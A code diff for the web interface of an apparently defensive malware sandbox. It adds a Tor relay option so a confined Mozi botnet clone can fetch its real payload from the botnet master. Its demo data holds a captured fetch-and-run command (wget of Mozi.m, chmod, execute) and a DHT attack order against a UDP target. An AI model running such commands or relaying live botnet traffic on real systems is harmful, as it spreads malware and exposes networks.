@@ -877,7 +877,7 @@
 
   // ---------- SBX Vivarium : propositions de permanence et pensionnaire (#4667) ; armer/retirer (#4674) ----------
   // Seul geste : POST /pensionnaire (X-SBX-Geste) après confirmation ; le service root applique (quota, audit).
-  var VIV={props:null,pens:null,lu:false,attente:false,dht:false},GESTE_PENSION=null;
+  var VIV={props:null,pens:null,lu:false,attente:false,dht:false,collecte:false},GESTE_PENSION=null;
   function boutonPension(action,id){var b=h('button',action==='armer'?'prim':null,action==='armer'?T("banc.vv.armer","Armer"):T("banc.vv.retirer","Retirer"));
     b.type='button';b.disabled=DEMO||VIV.attente;b.addEventListener('click',function(){pensionConfirmer(action,id);});return b;}
   // #4666 Partie B : adhésion RÉELLE à la DHT Mozi (V5) du pensionnaire armé — enregistre les échanges réels (pairs, ordres
@@ -885,15 +885,22 @@
   function boutonDht(id){var on=VIV.dht,b=h('button',on?null:'prim',on?T("banc.vv.dht.retirer","Couper l'adhésion DHT"):T("banc.vv.dht.armer","📡 Activer l'adhésion DHT"));
     b.type='button';b.disabled=DEMO||VIV.attente;b.title=T("banc.vv.dht.aide","Le clone rejoint la vraie DHT Mozi en UDP direct (lecture seule : jamais d'annonce) et les échanges sont enregistrés dans le rapport.");
     b.addEventListener('click',function(){pensionConfirmer(on?'dht-retirer':'dht-armer',id);});return b;}
+  // #4666 Partie A restante : relais de collecte (Tor, mode transparent) du pensionnaire armé — relaie TELLE QUELLE la
+  // vraie destination établie par le robot (reçue via l'adhésion DHT), pour collecter la charge réelle du maître.
+  function boutonCollecte(id){var on=VIV.collecte,b=h('button',on?null:'prim',on?T("banc.vv.collecte.retirer","Couper le relais de collecte"):T("banc.vv.collecte.armer","🛰 Activer le relais de collecte"));
+    b.type='button';b.disabled=DEMO||VIV.attente;b.title=T("banc.vv.collecte.aide","Relaie par Tor la vraie destination que le robot établit lui-même (ordre du maître), pour collecter la charge réelle. Refusé si un relais a déjà été réglé à la main.");
+    b.addEventListener('click',function(){pensionConfirmer(on?'collecte-retirer':'collecte-armer',id);});return b;}
   function pensionConfirmer(action,id){if(DEMO){erreur(T("banc.demo.geste","Démonstration : aucun geste envoyé."));return;}
     if(!RE_ID.test(id))return;GESTE_PENSION={action:action,id:id};
     // #4663 : si un choix de modèle est présent (geste depuis le bandeau), il accompagne l'armement ; sinon le pont retombe sur le défaut.
     if(action==='armer'){var sm=el('selModele');if(sm&&sm.value&&RE_MODELE.test(sm.value))GESTE_PENSION.modele=sm.value;}
     if(action==='dht-armer'||action==='dht-retirer'){el('confPensionTxt').textContent=action==='dht-armer'?T("banc.vv.conf.dht.armer","Activer l'adhésion DHT pour {id} ? Le clone parlera à la VRAIE DHT Mozi en UDP direct depuis le banc (l'IP du banc est exposée). Lecture seule : aucune annonce n'est relayée, aucun ordre n'est exécuté ; les échanges sont enregistrés.",{id:id}):T("banc.vv.conf.dht.retirer","Couper l'adhésion DHT pour {id} ? Le clone ne parlera plus à la vraie DHT.",{id:id});
       el('confPension').hidden=false;el('confPensionOui').focus();hauteur();return;}
+    if(action==='collecte-armer'||action==='collecte-retirer'){el('confPensionTxt').textContent=action==='collecte-armer'?T("banc.vv.conf.collecte.armer","Activer le relais de collecte pour {id} ? La vraie destination établie par le robot sera relayée par Tor pour récupérer la charge réelle. Refusé si un relais a déjà été réglé à la main.",{id:id}):T("banc.vv.conf.collecte.retirer","Couper le relais de collecte pour {id} ?",{id:id});
+      el('confPension').hidden=false;el('confPensionOui').focus();hauteur();return;}
     el('confPensionTxt').textContent=action==='armer'?T("banc.vv.conf.armer","Armer {id} en pensionnaire ? Son clone restera vivant au-delà d'un passage, borné en CPU et en mémoire ; un seul pensionnaire à la fois.",{id:id}):T("banc.vv.conf.retirer","Retirer le pensionnaire {id} ? Le vivarium sera de nouveau libre.",{id:id});
     el('confPension').hidden=false;el('confPensionOui').focus();hauteur();}
-  function pensionSonder(n){lire('pensionnaire').then(function(r){if(!r||r.__statut)return;VIV.pens=r.pensionnaire||null;VIV.dht=!!r.dht_arme;
+  function pensionSonder(n){lire('pensionnaire').then(function(r){if(!r||r.__statut)return;VIV.pens=r.pensionnaire||null;VIV.dht=!!r.dht_arme;VIV.collecte=!!r.collecte_armee;
     if(r.demande_en_attente&&n<12){setTimeout(function(){pensionSonder(n+1);},1500);return;}
     VIV.attente=false;var d=r.dernier;
     if(r.demande_en_attente)el('vvDernier').textContent=T("banc.r.delai","Demande déposée, pas encore appliquée par le service root.");
@@ -912,7 +919,7 @@
     if(!VIV.lu){pe.appendChild(h('div','vide','—'));el('vvN').textContent='';return;}
     if(q&&RE_ID.test(q.passage)){var t=h('div');add(t,h('b',null,T("banc.vv.pensionnaire","🦎 Pensionnaire : {id}",{id:q.passage})),h('span','note',' '+T("banc.vv.depuis","depuis {t}",{t:q.depuis||'—'})));
       var o=h('button',null,T("banc.vv.voir","Voir le passage"));o.type='button';o.addEventListener('click',function(){choisir(q.passage);});
-      add(pe,t,o,boutonDht(q.passage),boutonPension('retirer',q.passage));}
+      add(pe,t,o,boutonDht(q.passage),boutonCollecte(q.passage),boutonPension('retirer',q.passage));}
     else pe.appendChild(h('div',null,T("banc.vv.aucun","Aucun pensionnaire : le vivarium est vide.")));
     el('vvN').textContent=nb(P.length);el('vvInfo').textContent=q?T("banc.vv.occupe","1 pensionnaire"):T("banc.vv.libre","libre");
     if(!P.length)pr.appendChild(h('div','vide',T("banc.vv.vide","Aucune proposition : aucun C2 vivant vu par le puits.")));
@@ -961,7 +968,7 @@
     if(!VIV.lu){a.hidden=true;return;}a.hidden=false;var q=VIV.pens,P=(VIV.props||[]).filter(function(x){return RE_ID.test(x.passage);});
     if(VIV.attente){a.appendChild(h('span','etat',T("banc.r.attente","Demande envoyée, application en cours…")));return;}
     if(q&&RE_ID.test(q.passage)){var s=h('span','etat');add(s,document.createTextNode('🦎 '+T("banc.bv.act.arme","Armé :")+' '),h('b','mono',q.passage),
-        document.createTextNode(' · '+T("banc.vv.depuis","depuis {t}",{t:q.depuis||'—'})));add(a,s,h('span','bqe '+(VIV.dht?'cyan':''),VIV.dht?'📡 '+T("banc.bv.act.dht.on","adhésion DHT active"):T("banc.bv.act.dht.off","adhésion DHT coupée")),boutonDht(q.passage),boutonPension('retirer',q.passage));return;}
+        document.createTextNode(' · '+T("banc.vv.depuis","depuis {t}",{t:q.depuis||'—'})));add(a,s,h('span','bqe '+(VIV.dht?'cyan':''),VIV.dht?'📡 '+T("banc.bv.act.dht.on","adhésion DHT active"):T("banc.bv.act.dht.off","adhésion DHT coupée")),h('span','bqe '+(VIV.collecte?'cyan':''),VIV.collecte?'🛰 '+T("banc.bv.act.collecte.on","relais de collecte actif"):T("banc.bv.act.collecte.off","relais de collecte coupé")),boutonDht(q.passage),boutonCollecte(q.passage),boutonPension('retirer',q.passage));return;}
     var cible=null,bp=BV_DERNIER&&BV_DERNIER.passage;
     P.forEach(function(x){if(!cible&&!x.arme&&x.passage===bp)cible=x.passage;});
     if(!cible)P.forEach(function(x){if(!cible&&!x.arme)cible=x.passage;});
@@ -971,7 +978,7 @@
   function vivariumLire(){if(DEMO){VIV={lu:true,pens:null,props:[{t:new Date().toISOString(),passage:'20261208110009-6876f816',arch:'arm',c2:['tcp/5555'],arme:false}]};vivariumRendre();bvLire();return;}
     Promise.all([lire('propositions'),lire('pensionnaire')]).then(function(r){
       if(r[0]&&!r[0].__statut){VIV.props=r[0].propositions||[];VIV.lu=true;}
-      if(r[1]&&!r[1].__statut){VIV.pens=r[1].pensionnaire||null;VIV.dht=!!r[1].dht_arme;}vivariumRendre();}).catch(function(){});
+      if(r[1]&&!r[1].__statut){VIV.pens=r[1].pensionnaire||null;VIV.dht=!!r[1].dht_arme;VIV.collecte=!!r[1].collecte_armee;}vivariumRendre();}).catch(function(){});
     modelesLire();bvLire();}
 
   // ---------- SBX Vivarium : bandeau vivant du pensionnaire (#4677, étape 1) : sur DONNÉES ENREGISTRÉES ----------
@@ -1005,7 +1012,9 @@
     var grp=d.c2||[],ems=[],noms={},cves={},al=d.alertes||[];
     grp.forEach(function(g){(g.echanges||[]).forEach(function(x){if(x.exploit){ems.push(x.exploit);if(!noms[x.exploit.nom])noms[x.exploit.nom]=x.exploit;(x.exploit.cve||[]).forEach(function(v){cves[v]=1;});}});});
     var sum=h('summary'),l1=h('div','l1');
-    add(l1,h('span','fam','🦎 '+(arme?T("banc.bv.titre.pens","Pensionnaire armé"):T("banc.bv.titre.libre","Vivarium libre — dernier passage à C2 vu"))));
+    add(l1,h('span','fam','🦎 '+(arme?T("banc.bv.titre.pens","Pensionnaire armé"):d.source==='choisi'?T("banc.bv.titre.choisi","Passage choisi : {id}",{id:d.passage||'?'}):T("banc.bv.titre.libre","Vivarium libre — dernier passage à C2 vu"))));
+    var og=d.origine;if(og){var ot=og.type==='session'?T("banc.bv.origine.session","Origine : session telnet rejouée {s} · décor {d} · {n} étape(s)",{s:og.session||'?',d:og.decor||'?',n:og.etapes==null?'?':og.etapes})+((og.chaine||[]).length>1?' · '+T("banc.bv.origine.chaine","chaîne de {n} sessions",{n:og.chaine.length}):''):T("banc.bv.origine.echantillon","Origine : échantillon {sha}",{sha:(og.sha256||'').slice(0,16)+'…'});
+      add(l1,h('span','note',' · '+ot));}
     var dr=h('span','droite');
     // état BRUT (pas une note) : vivant/éteint seulement si armé ; sinon simple ancienneté du dernier C2 vu
     if(arme)dr.appendChild(h('span','bqe '+(vit?'cyan':''),(vit?'🫀 '+T("banc.bv.vivant","vivant"):'💤 '+T("banc.bv.eteint","éteint"))+' · '+bvAge(e.fraicheur_s)));
@@ -1107,12 +1116,14 @@
       {t:'2026-12-08T11:00:09Z',type:'telechargement',commande:'cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m',n:4},
       {t:'2026-12-08T11:00:12Z',type:'ordre_dht',ordre:'atk',cible:'<ip>:53:udp',signe:true,n:2},
       {t:'2026-12-08T11:00:14Z',type:'ordre_dht',ordre:'maj',url:'http://<ip>/Mozi.m',signe:false}]};
-  function bvLire(){if(DEMO){bvRendre(BV_DEMO);return;}
-    lire('pensionnaire/vivant').then(function(r){if(!r||r.__statut)return;bvRendre(r);}).catch(function(){});}
+  // Le bandeau suit le passage CHOISI dans la liste (BV_SEL) ; sans choix : pensionnaire armé, sinon dernier C2 vivant.
+  var BV_SEL=null;
+  function bvLire(){if(DEMO){bvRendre(BV_DEMO);return;}var sel=BV_SEL;
+    lire('pensionnaire/vivant'+(sel?'?passage='+encodeURIComponent(sel):'')).then(function(r){if(!r||r.__statut||sel!==BV_SEL)return;bvRendre(r);}).catch(function(){});}
 
   // ---------- sélection, direct ----------
   function remiseFlux(){ETAT.st={off:0,texte:'',taille:null};ETAT.so={off:0,texte:''};ETAT.c2=null;ETAT.conv=null;}
-  function choisir(id){arreter();ETAT.sel=id;ETAT.etape=0;ETAT.analyse=null;remiseFlux();
+  function choisir(id){arreter();ETAT.sel=id;if(RE_ID.test(id)){BV_SEL=id;bvLire();}ETAT.etape=0;ETAT.analyse=null;remiseFlux();
     ETAT.direct=!!(ETAT.enCours&&ETAT.enCours.id===id);liste();entete();if(!el('relais').hidden)relaisLire();
     if(DEMO){ETAT.analyse=DEMO_ANALYSE[id]||null;if(ETAT.analyse){ETAT.st.texte=DEMO_STRACE;ETAT.st.off=ETAT.st.taille=DEMO_STRACE.length;}rendreLecteur();groupes();return;}
     lire('passages/'+id+'/analyse').then(function(a){if(ETAT.sel!==id)return;if(a&&!a.__statut)ETAT.analyse=a;groupes();rendreLecteur();
